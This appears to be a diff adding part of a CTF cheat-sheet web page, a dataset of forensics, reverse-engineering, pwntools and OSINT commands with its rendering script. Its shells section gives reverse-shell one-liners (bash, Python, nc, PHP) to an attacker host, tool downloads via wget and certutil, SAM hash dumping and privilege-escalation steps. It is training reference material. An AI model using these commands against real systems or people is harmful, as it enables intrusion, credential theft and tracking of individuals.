+      {"name":"Identify file type","cmd":"file suspicious","desc":"Magic bytes beat the extension. Always start here.","tags":["file"]},
+      {"name":"Readable strings","cmd":"strings -n 8 file | grep -i flag","desc":"Longest quick win in forensics. -n sets minimum length.","tags":["strings"]},
+      {"name":"All metadata","cmd":"exiftool image.jpg","desc":"Comments, GPS, software, timestamps. Flags hide in EXIF comments.","tags":["exiftool","metadata"]}
+    ]},
+    {"label":"Embedded &amp; carving","items":[
+      {"name":"Scan for embedded files","cmd":"binwalk file","desc":"Finds appended zips, images, filesystems inside one blob.","tags":["binwalk"]},
+      {"name":"Extract everything","cmd":"binwalk -e file","desc":"Auto-carve embedded content. --dd for custom signatures.","tags":["binwalk","carve"]},
+      {"name":"Carve by signature","cmd":"foremost -i disk.img -o out/","desc":"Recover deleted/embedded files from raw images.","tags":["foremost"]}
+    ]},
+    {"label":"Steganography","items":[
+      {"name":"steghide extract","cmd":"steghide extract -sf image.jpg","desc":"JPG/BMP/WAV. Try an empty passphrase first (just press Enter).","tags":["steghide"]},
+      {"name":"Brute steghide passphrase","cmd":"stegseek image.jpg rockyou.txt","desc":"Blazing fast steghide cracker. Often instant.","tags":["stegseek"]},
+      {"name":"LSB in PNG/BMP","cmd":"zsteg -a image.png","desc":"Checks every LSB channel/bit-order for hidden data.","tags":["zsteg","lsb"]},
+      {"name":"Audio spectrogram","cmd":"sox in.wav -n spectrogram","desc":"Flags drawn in the frequency domain. Or open in Audacity → Spectrogram.","tags":["audio","stego"]}
+    ]},
+    {"label":"Memory (Volatility 3)","items":[
+      {"name":"Image info","cmd":"vol -f dump.raw windows.info","desc":"Identify the OS/build before other plugins.","tags":["volatility"]},
+      {"name":"Process list","cmd":"vol -f dump.raw windows.pslist","desc":"Running processes. Also windows.pstree, windows.cmdline.","tags":["volatility"]},
+      {"name":"Dump password hashes","cmd":"vol -f dump.raw windows.hashdump","desc":"Pull SAM hashes straight from memory.","tags":["volatility"]},
+      {"name":"Find files in memory","cmd":"vol -f dump.raw windows.filescan","desc":"Then windows.dumpfiles to extract one by offset.","tags":["volatility"]}
+    ]}
+  ]},
+  {"id":"rev","num":"004","title":"Reverse Engineering","desc":"Understand a binary without the source. Triage first, decompile second.","groups":[
+    {"label":"Triage","items":[
+      {"name":"File type &amp; protections","cmd":"file binary","desc":"Arch, 32/64-bit, statically linked, stripped? Decides everything next.","tags":["file"]},
+      {"name":"Hunt strings","cmd":"strings -n 6 binary | grep -iE 'flag|pass|key'","desc":"Free win before you ever open a disassembler.","tags":["strings"]},
+      {"name":"Detect a packer","cmd":"strings binary | grep -i UPX","desc":"'UPX!' magic = packed. Unpack before analysing.","tags":["packer"]},
+      {"name":"Unpack UPX","cmd":"upx -d binary","desc":"Restores the original binary in place.","tags":["upx"]}
+    ]},
+    {"label":"Static analysis","items":[
+      {"name":"Disassemble (Intel)","cmd":"objdump -d -M intel binary","desc":"Readable Intel syntax disassembly of every section.","tags":["objdump"]},
+      {"name":"Read a data section","cmd":"objdump -s -j .rodata binary","desc":"Dump constants and strings from .rodata.","tags":["objdump"]},
+      {"name":"ELF headers","cmd":"readelf -a binary","desc":"Sections, symbols, dynamic entries — the full ELF map.","tags":["readelf"]},
+      {"name":"radare2 quick look","cmd":"r2 -A binary  # afl; pdf @main; VV","desc":"Auto-analyse, list functions, disasm main, graph view.","tags":["radare2"]}
+    ]},
+    {"label":"Dynamic &amp; decompilers","items":[
+      {"name":"Trace library calls","cmd":"ltrace ./binary","desc":"See strcmp/memcmp args — passwords often compared in the clear.","tags":["ltrace"]},
+      {"name":"Trace syscalls","cmd":"strace ./binary","desc":"File opens, network, execs. Great for anti-debug spotting.","tags":["strace"]},
+      {"name":"Ghidra workflow","cmd":"Import → Auto-analyze → decompile main","desc":"Free NSA decompiler. Keys: L rename, ; comment, double-click to follow.","type":"res","tags":["ghidra"]},
+      {"name":"Decompile Python .pyc","cmd":"uncompyle6 file.pyc  # or pycdc","desc":"Recover source from bytecode. decompyle3 for 3.7+.","tags":["python","pyc"]}
+    ]}
+  ]},
+  {"id":"pwn","num":"005","title":"Binary Exploitation","desc":"Memory corruption to code execution. Check protections, find the offset, build the chain.","groups":[
+    {"label":"Recon the binary","items":[
+      {"name":"Check protections","cmd":"checksec --file=./chall","desc":"No canary → overflow. No PIE → fixed addrs. NX → ROP not shellcode.","tags":["checksec"]},
+      {"name":"Find the offset","cmd":"cyclic 200   # then: cyclic -l 0x6161616c","desc":"De Bruijn pattern → crash → look up the offset. pwntools built-in.","tags":["pwntools","offset"]},
+      {"name":"Search ROP gadgets","cmd":"ROPgadget --binary ./chall | grep 'pop rdi'","desc":"Find the gadgets to build your ROP chain.","tags":["rop"]},
+      {"name":"one_gadget (libc RCE)","cmd":"one_gadget libc.so.6","desc":"Single magic addresses that pop a shell from libc.","tags":["libc"]}
+    ]},
+    {"label":"Debug","items":[
+      {"name":"Break &amp; run in GEF/pwndbg","cmd":"gdb ./chall  # b *main+40 ; r ; pattern offset $rsp","desc":"Install gef or pwndbg first for a sane gdb experience.","tags":["gdb"]},
+      {"name":"Leak GOT/PLT","cmd":"objdump -R ./chall","desc":"Dynamic relocations — targets for a GOT overwrite.","tags":["got"]}
+    ]},
+    {"label":"pwntools skeleton","items":[
+      {"name":"Exploit script starter","cmd":"from pwn import *\ncontext.binary = elf = ELF('./chall')\np = process('./chall')          # remote('host',1337)\noffset = 72\npayload = flat(b'A'*offset, p64(elf.sym['win']))\np.sendlineafter(b'> ', payload)\np.interactive()","desc":"Copy, set the offset and target, and iterate. Swap process→remote for the box.","tags":["pwntools","template"]},
+      {"name":"Format-string payload","cmd":"payload = fmtstr_payload(6, {elf.got['exit']: elf.sym['win']})","desc":"pwntools auto-builds the %n write. 6 = your arg offset on the stack.","tags":["fmtstr"]}
+    ]}
+  ]},
+  {"id":"osint","num":"006","title":"OSINT","desc":"Find the human behind the handle. Dorks, images, metadata and username hunting.","groups":[
+    {"label":"Search &amp; dorks","items":[
+      {"name":"Google dork operators","cmd":"site: filetype:pdf intitle:index.of inurl:admin intext:\"password\"","desc":"Combine operators to surface exposed files and panels.","tags":["dorks"]},
+      {"name":"Certificate subdomains","cmd":"crt.sh/?q=%25.target.com","desc":"Every cert ever issued = a subdomain map, for free.","type":"res","url":"https://crt.sh","tags":["crtsh"]},
+      {"name":"Wayback URLs","cmd":"waybackurls target.com","desc":"Historical URLs, old endpoints and leaked paths from the archive.","tags":["wayback"]}
+    ]},
+    {"label":"People &amp; accounts","items":[
+      {"name":"Hunt a username","cmd":"sherlock <username>","desc":"Checks 300+ sites for the same handle. Also: maigret.","tags":["sherlock"]},
+      {"name":"Check an email","cmd":"holehe target@example.com","desc":"Which sites that email is registered on, without alerting the owner.","tags":["holehe"]},
+      {"name":"Harvest a domain","cmd":"theHarvester -d target.com -b all","desc":"Emails, subdomains and hosts from public sources.","tags":["harvester"]}
+    ]},
+    {"label":"Images &amp; metadata","items":[
+      {"name":"Pull GPS from a photo","cmd":"exiftool -gps* photo.jpg","desc":"Geotagged photos hand you exact coordinates.","tags":["exiftool","gps"]},
+      {"name":"Reverse image search","cmd":"Yandex / Google Lens / TinEye","desc":"Yandex is often the strongest for faces and places.","type":"res","url":"https://yandex.com/images/","tags":["image"]},
+      {"name":"whois a domain","cmd":"whois target.com","desc":"Registrar, dates and sometimes an unredacted contact.","tags":["whois"]}
+    ]}
+  ]},
+  {"id":"workflow","num":"007","title":"Shells, Privesc &amp; Workflow","desc":"The muscle memory: catch a shell, make it usable, escalate, move files. Listener first: nc -lvnp 4444","groups":[
+    {"label":"Reverse shells (one reliable each)","items":[
+      {"name":"Bash reverse shell","cmd":"bash -i >& /dev/tcp/<LHOST>/4444 0>&1","desc":"The go-to when bash is present. Needs /dev/tcp support.","tags":["shell","bash"]},
+      {"name":"Python3 PTY shell","cmd":"python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"<LHOST>\",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn(\"/bin/bash\")'","desc":"Spawns an interactive PTY straight away. Very reliable.","tags":["shell","python"]},
+      {"name":"mkfifo / nc shell","cmd":"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <LHOST> 4444 >/tmp/f","desc":"When nc has no -e flag. Portable fallback.","tags":["shell","nc"]},
+      {"name":"PHP reverse shell","cmd":"php -r '$s=fsockopen(\"<LHOST>\",4444);exec(\"/bin/sh -i <&3 >&3 2>&3\");'","desc":"For web targets running PHP.","tags":["shell","php"]}
+    ]},
+    {"label":"Upgrade to a full TTY","items":[
+      {"name":"Spawn a PTY","cmd":"python3 -c 'import pty;pty.spawn(\"/bin/bash\")'","desc":"Step 1. Then Ctrl+Z to background.","tags":["tty"]},
+      {"name":"Fix the terminal","cmd":"stty raw -echo; fg; export TERM=xterm","desc":"Step 2. Now you get arrows, tab-complete and Ctrl+C.","tags":["tty"]}
+    ]},
+    {"label":"Linux privesc","items":[
+      {"name":"Run linPEAS","cmd":"./linpeas.sh | tee peas.txt","desc":"Automated privesc enumeration. Read the red/yellow hits.","tags":["privesc","linpeas"]},
+      {"name":"Find SUID binaries","cmd":"find / -perm -4000 -type f 2>/dev/null","desc":"Cross-check each against GTFOBins for a root path.","tags":["suid"]},
+      {"name":"What can I sudo?","cmd":"sudo -l","desc":"Allowed commands → GTFOBins → often instant root.","tags":["sudo"]},
+      {"name":"Check capabilities","cmd":"getcap -r / 2>/dev/null","desc":"cap_setuid on python/perl = game over.","tags":["caps"]},
+      {"name":"GTFOBins","cmd":"gtfobins.github.io","desc":"How to abuse any SUID/sudo binary to escalate. Bookmark it.","type":"res","url":"https://gtfobins.github.io","tags":["gtfobins"]}
+    ]},
+    {"label":"File transfer","items":[
+      {"name":"Serve a folder (attacker)","cmd":"python3 -m http.server 8000","desc":"Instant HTTP server to host your tools.","tags":["transfer","http"]},
+      {"name":"Download (Linux target)","cmd":"wget http://<LHOST>:8000/linpeas.sh","desc":"Or curl -O. Drop into /tmp and chmod +x.","tags":["transfer"]},
+      {"name":"Download (Windows target)","cmd":"certutil -urlcache -f http://<LHOST>:8000/nc.exe nc.exe","desc":"Or PowerShell: iwr -uri http://.. -o out.exe.","tags":["transfer","windows"]}
+    ]}
+  ]}
+ ],
+ "tables":[
+  {"title":"Encoding quick-reference","cols":["Encoding","Looks like","Decode"],"rows":[
+    ["Base64","A-Z a-z 0-9 + /  = padding","base64 -d"],
+    ["Base32","A-Z 2-7  = padding","base32 -d"],
+    ["Hex","0-9 a-f, even length","xxd -r -p"],
+    ["URL","%20 %2F %3D","CyberChef URL Decode"],
+    ["ROT13","shifted letters","tr 'A-Za-z' 'N-ZA-Mn-za-m'"],
+    ["Binary","01000110 groups of 8","CyberChef From Binary"],
+    ["Decimal/ASCII","70 76 65 71","CyberChef From Charcode"]
+  ]},
+  {"title":"Hash formats &amp; hashcat modes","cols":["Hash","Length / prefix","hashcat -m"],"rows":[
+    ["MD5","32 hex","0"],
+    ["SHA-1","40 hex","100"],
+    ["SHA-256","64 hex","1400"],
+    ["NTLM","32 hex","1000"],
+    ["sha512crypt","$6$...","1800"],
+    ["bcrypt","$2a$ / $2b$","3200"],
+    ["MySQL4.1+","* + 40 hex","300"],
+    ["WPA/WPA2","hccapx / 22000","22000"]
+  ]}
+ ]
+}
+</script>
+
+<script>
+(function(){
+  "use strict";
+  var DATA = JSON.parse(document.getElementById('dataset').textContent);
+  function stripAmp(s){return String(s).replace(/&amp;/g,'&');}
+
+  /* ---------- render tips ---------- */
+  var tg = document.getElementById('tips-grid');
+  DATA.tips.forEach(function(tip,i){
+    var el = document.createElement('div');
+    el.className = 'tip reveal';
+    el.style.transitionDelay = (i*70)+'ms';
+    var num = document.createElement('div'); num.className='tnum'; num.textContent='// '+String(i+1).padStart(2,'0');
+    var tt = document.createElement('div'); tt.className='tt'; tt.textContent=tip.t;
+    var p = document.createElement('p');
+    // body with inline code at the end
+    p.textContent = tip.body + ' ';
+    var code = document.createElement('code'); code.textContent = tip.code;
+    p.appendChild(code);
+    var glow = document.createElement('div'); glow.className='glow';
+    el.appendChild(num); el.appendChild(tt); el.appendChild(p); el.appendChild(glow);
+    tg.appendChild(el);
+  });
+  // word-reveal the tips headline
+  var tipsHead=document.querySelector('.tips-head');
+  if(tipsHead){ var thText=tipsHead.textContent; tipsHead.classList.remove('reveal'); tipsHead.classList.add('reveal-text'); splitWords(tipsHead, thText); }
+
+  /* ---------- render chips ---------- */
+  var chips = document.getElementById('chips');
+  var allChip = mkChip('All', '', true);
+  chips.appendChild(allChip);
+  DATA.categories.forEach(function(cat){
+    var count = cat.groups.reduce(function(a,g){return a+g.items.length;},0);
+    var c = mkChip(stripAmp(cat.title), cat.id, false, count);
+    chips.appendChild(c);
+  });
+  function mkChip(label, id, active, count){
+    var c = document.createElement('div');
+    c.className = 'chip'+(active?' active':'');
+    c.dataset.cat = id;
+    c.textContent = label;
+    if(count){ var s=document.createElement('span'); s.className='c'; s.textContent=count; c.appendChild(s); }
+    c.addEventListener('click', function(){
+      document.querySelectorAll('.chip').forEach(function(x){x.classList.remove('active');});
+      c.classList.add('active');
+      activeCat = id;
+      applyFilter();
+      if(id){ var sec=document.getElementById('cat-'+id); if(sec){ window.scrollTo({top:sec.offsetTop-140,behavior:'smooth'}); } }
+    });
+    return c;
+  }
+
+  /* ---------- render categories ---------- */
+  var cats = document.getElementById('cats');
+  var totalCmds = 0;
+  DATA.categories.forEach(function(cat){
+    var sec = document.createElement('section');
+    sec.className='cat'; sec.id='cat-'+cat.id; sec.dataset.cat=cat.id;
+
+    var head = document.createElement('div'); head.className='cat-head';
+    var num = document.createElement('div'); num.className='cat-num reveal'; num.textContent=cat.num;
+    var meta = document.createElement('div'); meta.className='cat-meta';
+    var t = document.createElement('div'); t.className='cat-title reveal-text'; splitWords(t, stripAmp(cat.title));
+    var d = document.createElement('div'); d.className='cat-desc reveal-line'; d.textContent=cat.desc;
+    meta.appendChild(t); meta.appendChild(d);
+    head.appendChild(num); head.appendChild(meta);
+    sec.appendChild(head);
+
+    var tabwrap = document.createElement('div'); tabwrap.className='tabwrap';
+    var tablist = document.createElement('div'); tablist.className='tablist'; tablist.setAttribute('role','tablist');
+    var panels = document.createElement('div'); panels.className='tabpanels';
+
+    cat.groups.forEach(function(g, gi){
+      var btn = document.createElement('button'); btn.type='button'; btn.className='tabbtn'+(gi===0?' active':'');
+      var bidx = document.createElement('span'); bidx.className='idx'; bidx.textContent=String(gi+1).padStart(2,'0');
+      var blab = document.createElement('span'); blab.className='lab'; blab.innerHTML=g.label;
+      var bcnt = document.createElement('span'); bcnt.className='cnt'; bcnt.textContent=g.items.length;
+      btn.appendChild(bidx); btn.appendChild(blab); btn.appendChild(bcnt);
+
+      var panel = document.createElement('div'); panel.className='tabpanel'+(gi===0?' active':''); panel.dataset.group='1';
+      var pl = document.createElement('div'); pl.className='plabel'; pl.innerHTML=g.label; panel.appendChild(pl);
+      var cards = document.createElement('div'); cards.className='cards';
+      g.items.forEach(function(it, ii){
+        totalCmds++;
+        var c = buildCard(it, cat); c.style.setProperty('--i', ii); cards.appendChild(c);
+      });
+      panel.appendChild(cards);
+
+      btn.addEventListener('click', function(){ switchTab(tablist, panels, gi); });
+      tablist.appendChild(btn); panels.appendChild(panel);
+    });
+
+    tabwrap.appendChild(tablist); tabwrap.appendChild(panels);
+    sec.appendChild(tabwrap);
+    cats.appendChild(sec);
+  });
+
+  function splitWords(el, text){
+    el.textContent='';
+    var words=String(text).split(' ');
+    words.forEach(function(w, i){
+      var wr=document.createElement('span'); wr.className='word';
+      var inner=document.createElement('span'); inner.textContent=w;
+      inner.style.transitionDelay=(i*55)+'ms';
+      wr.appendChild(inner);
+      el.appendChild(wr);
+      if(i<words.length-1) el.appendChild(document.createTextNode(' '));
+    });
+  }
+  function switchTab(tablist, panels, gi){
+    var btns=tablist.querySelectorAll('.tabbtn');
+    var pans=panels.querySelectorAll('.tabpanel');
+    for(var i=0;i<btns.length;i++){ btns[i].classList.toggle('active', i===gi); pans[i].classList.toggle('active', i===gi); }
+    animatePanel(pans[gi]);
+  }
+  function animatePanel(panel){
+    if(!panel) return;
+    panel.classList.remove('animate'); void panel.offsetWidth; panel.classList.add('animate');
+  }
+
+  function buildCard(it, cat){
+    var isRes = it.type==='res';
+    var card = document.createElement('div');
+    card.className='card'+(isRes?' res':'');
+    var haystack = (it.name+' '+it.cmd+' '+it.desc+' '+(it.tags||[]).join(' ')+' '+stripAmp(cat.title)).toLowerCase();
+    card.dataset.search = haystack;
+    card.dataset.cat = cat.id;
+    card.dataset.copy = it.cmd;
+
+    var top = document.createElement('div'); top.className='card-top';
+    var name = document.createElement('div'); name.className='card-name'; name.textContent=it.name;
+    var ci = document.createElement('div'); ci.className='copy-ic';
+    ci.textContent = isRes ? 'open ↗' : 'copy';
+    top.appendChild(name); top.appendChild(ci);
+
+    var cmd = document.createElement('div'); cmd.className='cmd';
+    if(isRes && it.url){
+      var a = document.createElement('a'); a.href=it.url; a.target='_blank'; a.rel='noopener';
+      a.textContent = it.cmd; a.addEventListener('click',function(e){e.stopPropagation();});
+      cmd.appendChild(a);
+    } else {
+      cmd.textContent = it.cmd;
+    }
+
+    var desc = document.createElement('div'); desc.className='card-desc'; desc.textContent=it.desc;
+
+    card.appendChild(top); card.appendChild(cmd); card.appendChild(desc);
+
+    if(it.tags && it.tags.length){
+      var tags = document.createElement('div'); tags.className='tags';
+      it.tags.forEach(function(tg){ var s=document.createElement('span'); s.className='tag'; s.textContent=tg; tags.appendChild(s); });
+      card.appendChild(tags);
+    }
+
+    // mouse glow
+    card.addEventListener('mousemove', function(e){
+      var r=card.getBoundingClientRect();
+      card.style.setProperty('--mx',(e.clientX-r.left)+'px');
+      card.style.setProperty('--my',(e.clientY-r.top)+'px');
+    });
+    // copy on click
+    card.addEventListener('click', function(){
+      if(isRes && it.url){ window.open(it.url,'_blank','noopener'); return; }
+      copyText(it.cmd, card, ci);
+    });
+    return card;
+  }
+
+  /* ---------- copy ---------- */
+  var toast = document.getElementById('toast');
+  var toastEcho = toast.querySelector('.cmd-echo');
+  var toastTimer;
+  function copyText(text, card, ci){
+    var done = function(){
+      if(card){ card.classList.add('copied'); if(ci) ci.textContent='✓ copied'; setTimeout(function(){card.classList.remove('copied'); if(ci) ci.textContent='copy';},1400); }
+      toastEcho.textContent = text.length>60 ? text.slice(0,60)+'…' : text;
+      toast.classList.add('show');
+      clearTimeout(toastTimer);
+      toastTimer=setTimeout(function(){toast.classList.remove('show');},1900);
+    };
+    if(navigator.clipboard && navigator.clipboard.writeText){
+      navigator.clipboard.writeText(text).then(done, function(){ fallbackCopy(text); done(); });
+    } else { fallbackCopy(text); done(); }
+  }
+  function fallbackCopy(text){
+    var ta=document.createElement('textarea'); ta.value=text; ta.style.position='fixed'; ta.style.opacity='0';
+    document.body.appendChild(ta); ta.select();
+    try{document.execCommand('copy');}catch(e){}
+    document.body.removeChild(ta);
+  }
+
+  /* ---------- render reference tables ---------- */
+  var ref = document.getElementById('ref');
+  var refSec = document.createElement('section'); refSec.className='cat';
+  var rh = document.createElement('div'); rh.className='cat-head reveal';
+  var rn = document.createElement('div'); rn.className='cat-num'; rn.textContent='REF';
+  var rm = document.createElement('div'); rm.className='cat-meta';
+  var rt = document.createElement('div'); rt.className='cat-title'; rt.textContent='Reference tables';
+  var rd = document.createElement('div'); rd.className='cat-desc'; rd.textContent='The two lookups you reach for every crypto and cracking challenge.';
+  rm.appendChild(rt); rm.appendChild(rd); rh.appendChild(rn); rh.appendChild(rm); refSec.appendChild(rh);
+  DATA.tables.forEach(function(tb){
+    var g=document.createElement('div'); g.className='group';
+    var gl=document.createElement('div'); gl.className='group-label reveal'; gl.innerHTML=tb.title; g.appendChild(gl);
+    var wrap=document.createElement('div'); wrap.className='tbl-wrap reveal';
+    var table=document.createElement('table');
+    var thead=document.createElement('thead'); var trh=document.createElement('tr');
+    tb.cols.forEach(function(c){var th=document.createElement('th'); th.textContent=c; trh.appendChild(th);});
+    thead.appendChild(trh); table.appendChild(thead);
+    var tbody=document.createElement('tbody');
+    tb.rows.forEach(function(r){
+      var tr=document.createElement('tr');
+      r.forEach(function(cell,idx){var td=document.createElement('td'); if(idx===r.length-1) td.className='mono-accent'; td.textContent=cell; tr.appendChild(td);});
+      tbody.appendChild(tr);
+    });
+    table.appendChild(tbody); wrap.appendChild(table); g.appendChild(wrap); refSec.appendChild(g);
+  });
+  ref.appendChild(refSec);
+
+  /* ---------- search + filter ---------- */
+  var search = document.getElementById('search');
+  var noresult = document.getElementById('noresult');
+  var activeCat = '';
+  var allCards = Array.prototype.slice.call(document.querySelectorAll('.card'));
+
+  function applyFilter(){
+    var q = search.value.trim().toLowerCase();
+    var terms = q.split(/\s+/).filter(Boolean);
+    var searching = terms.length>0;
+    document.body.classList.toggle('searching', searching);
+    var anyVisible=false;
+    allCards.forEach(function(card){
+      var okCat = !activeCat || card.dataset.cat===activeCat;
+      var okQ = terms.every(function(t){return card.dataset.search.indexOf(t)>-1;});
+      var show = okCat && okQ;
+      card.style.display = show?'':'none';
+      if(show) anyVisible=true;
+    });
+    // panels: when searching, flatten and hide empty ones; otherwise let the tabs/CSS control visibility
+    document.querySelectorAll('#cats .tabpanel').forEach(function(p){
+      if(searching){
+        var vis=p.querySelectorAll('.card:not([style*="display: none"])').length;
+        p.classList.toggle('hide', vis===0);
+      } else {
+        p.classList.remove('hide');
+      }
+    });
+    document.querySelectorAll('#cats .cat').forEach(function(sec){
+      var vis=sec.querySelectorAll('.card:not([style*="display: none"])').length;
+      sec.classList.toggle('hide', vis===0);
+    });
+    noresult.style.display = anyVisible?'none':'block';
+  }
+  var deb;
+  search.addEventListener('input', function(){ clearTimeout(deb); deb=setTimeout(applyFilter,90); });
+
+  // keyboard shortcuts
+  document.addEventListener('keydown', function(e){
+    if(e.key==='/' && document.activeElement!==search){ e.preventDefault(); search.focus(); search.select(); }
+    else if(e.key==='Escape' && document.activeElement===search){ search.value=''; applyFilter(); search.blur(); }
+  });
+
+  /* ---------- nav scroll state ---------- */
+  var nav=document.getElementById('nav');
+  window.addEventListener('scroll', function(){ nav.classList.toggle('scrolled', window.scrollY>40); }, {passive:true});
+
+  /* ---------- reveal on scroll (reversible: removing .in plays it back on scroll up) ---------- */
+  var io=new IntersectionObserver(function(entries){
+    entries.forEach(function(en){ en.target.classList.toggle('in', en.isIntersecting); });
+  },{threshold:.12, rootMargin:'0px 0px -6% 0px'});
+  document.querySelectorAll('.reveal,.reveal-text,.reveal-line').forEach(function(el){io.observe(el);});
+
+  /* animate the active tab-panel's cards each time its category scrolls into view */
+  var catIO=new IntersectionObserver(function(entries){
+    entries.forEach(function(en){
+      if(en.isIntersecting && !document.body.classList.contains('searching')){
+        animatePanel(en.target.querySelector('.tabpanel.active'));
+      }
+    });
+  },{threshold:.06});
+  document.querySelectorAll('#cats .cat').forEach(function(s){catIO.observe(s);});
+
+  /* ---------- count-up stats ---------- */
+  var statEls=document.querySelectorAll('#stats .n');
+  // set commands count dynamically -> round down to nearest 10 + "+"
+  var rounded = Math.floor(totalCmds/10)*10;
+  statEls[0].dataset.count = rounded; statEls[0].dataset.suffix='+';
+  var counted=false;
+  var sio=new IntersectionObserver(function(entries){
+    entries.forEach(function(en){
+      if(en.isIntersecting && !counted){ counted=true; statEls.forEach(runCount); sio.disconnect(); }
+    });
+  },{threshold:.4});
+  sio.observe(document.getElementById('stats'));
+  function runCount(el){
+    var target=parseInt(el.dataset.count,10)||0; var suf=el.dataset.suffix||'';
+    if(target===0){ el.textContent='0'+suf; return; }
+    var start=performance.now(), dur=1100;
+    function step(now){
+      var p=Math.min((now-start)/dur,1);
+      var e=1-Math.pow(1-p,3);
+      el.textContent=Math.round(target*e)+suf;
+      if(p<1) requestAnimationFrame(step);
+    }
+    requestAnimationFrame(step);
+  }
+
+  /* ---------- text scramble on hero ---------- */
+  var glyphs='!<>-_\\/[]{}=+*^?#________';
+  function scramble(el){
+    var final=el.dataset.final||el.textContent; el.dataset.final=final;
+    var queue=[], len=final.length;
+    for(var i=0;i<len;i++){
+      var from='', to=final[i];
+      var startF=Math.floor(Math.random()*20), endF=startF+Math.floor(Math.random()*20)+10;
+      queue.push({from:from,to:to,start:startF,end:endF,char:''});
+    }
+    var frame=0, raf;
+    function update(){
+      var out='', complete=0;
+      for(var i=0;i<queue.length;i++){
+        var q=queue[i];
+        if(frame>=q.end){ complete++; out+=q.to; }
+        else if(frame>=q.start){
+          if(!q.char || Math.random()<0.28){ q.char=glyphs[Math.floor(Math.random()*glyphs.length)]; }
+          out+='<span style="color:var(--accent-dim);opacity:.85">'+q.char+'</span>';
+        } else { out+=q.from; }
+      }
+      el.innerHTML=out;
+      if(complete===queue.length){ el.textContent=final; return; }
+      frame++; raf=requestAnimationFrame(update);
+    }
+    update();
+  }
+  var heroEls=document.querySelectorAll('[data-scramble]');
+  setTimeout(function(){ heroEls.forEach(function(el,i){ setTimeout(function(){scramble(el);}, i*260); }); }, 240);
+
+})();
+</script>
+</body>
+</html>
